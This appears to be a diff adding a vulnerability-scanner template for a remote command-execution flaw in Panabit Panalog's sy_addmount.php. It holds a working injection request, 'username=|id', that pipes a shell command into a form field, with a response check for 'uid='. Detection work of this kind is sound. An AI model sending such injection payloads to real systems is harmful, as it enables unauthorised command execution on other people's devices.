@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-panabit-syaddmount-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/account/sy_addmount.php"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "username=|id"
+    AdditionalParams: ''
+    Remark: "username 参数拼接进 exec 命令，输出回显"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      uid=
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: Panabit Panalog
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Panabit Panalog sy_addmount.php 远程命令执行漏洞
+    Description: |
+      Panabit Panalog /account/sy_addmount.php 的 username 参数经 addslashes 后仍拼接进 exec 执行的 shell 命令，管道符可注入额外命令且响应直接回显输出。
+      判定依据：payload 仅执行 id（只读），响应包含 uid= 即证明命令执行。
+      已知边界：仅 Linux 部署命中。
+    Solution: |
+      对 username 参数做严格校验；升级官方补丁。
+  en:
+    Name: Panabit Panalog sy_addmount.php RCE
+    Description: |
+      The username parameter is concatenated into an exec() shell command despite addslashes; a pipe injects extra commands and the output is echoed. Detection: the payload only runs id; uid= in the response proves execution.
+      Known limits: Linux targets only.
+    Solution: |
+      Strictly validate the username parameter; apply patches.
